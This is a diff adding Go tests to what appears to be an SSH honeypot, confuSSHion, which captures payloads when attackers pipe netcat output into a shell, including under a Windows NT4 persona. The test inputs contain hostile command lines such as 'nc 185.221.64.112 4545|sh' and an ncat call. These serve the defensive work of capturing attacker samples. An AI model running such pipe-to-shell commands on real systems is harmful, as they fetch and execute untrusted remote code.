@@ -10,6 +10,7 @@ import (
 	"time"
 
 	"github.com/tstromberg/confuSSHion/pkg/env/ubuntuamd64"
+	"github.com/tstromberg/confuSSHion/pkg/env/windows11"
 	"github.com/tstromberg/confuSSHion/pkg/store"
 )
 
@@ -121,6 +122,42 @@ func TestNetcatPipeToShell(t *testing.T) {
 	}
 	if got == nil || got.path != "/dev/tcp/185.221.64.112/4545" || got.data != script {
 		t.Errorf("samples = %+v, want the script from tcp://185.221.64.112:4545", *samples)
+	}
+}
+
+// TestNetcatHarvestWithoutBinary checks the persona-independent fallback: an
+// environment that has neither nc nor a Unix shell still yields the bytes the
+// peer sends, while retaining its authentic command-not-found response.
+func TestNetcatHarvestWithoutBinary(t *testing.T) {
+	payload := "#!/bin/sh\necho fallback-captured\n" + strings.Repeat("#", 64)
+	srv := &fakeServer{serve: func(c net.Conn) { _, _ = c.Write([]byte(payload)) }} //nolint:errcheck // test peer
+	nt4, err := windows11.NewNT40(nil, windows11.Config{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	var samples []sample
+	h := New(Config{Env: nt4, Net: srv, OnSample: func(p, url string, _, data []byte) {
+		samples = append(samples, sample{p, url, string(data)})
+	}})
+	res := execNC(t, h, "nc 185.221.64.112 4545|sh")
+	h.WaitURLFetches()
+
+	if res.ExitCode == 0 || !strings.Contains(res.Stderr, "not recognized") {
+		t.Errorf("NT4 response exit=%d stdout=%q stderr=%q", res.ExitCode, res.Stdout, res.Stderr)
+	}
+	if len(srv.dialed) != 1 || len(samples) != 1 {
+		t.Fatalf("dialed=%v samples=%+v", srv.dialed, samples)
+	}
+	if samples[0].url != "tcp://185.221.64.112:4545" || samples[0].data != payload {
+		t.Errorf("sample=%+v", samples[0])
+	}
+}
+
+func TestExtractInputTCPCalls(t *testing.T) {
+	got := extractInputTCPCalls(`echo x; /usr/bin/nc -w 3 185.221.64.112 4545 | sh; ncat.exe 203.0.113.7 8080`)
+	if len(got) != 2 || got[0].host != "185.221.64.112" || got[0].port != "4545" ||
+		got[1].host != "203.0.113.7" || got[1].port != "8080" {
+		t.Fatalf("calls = %+v", got)
 	}
 }
 
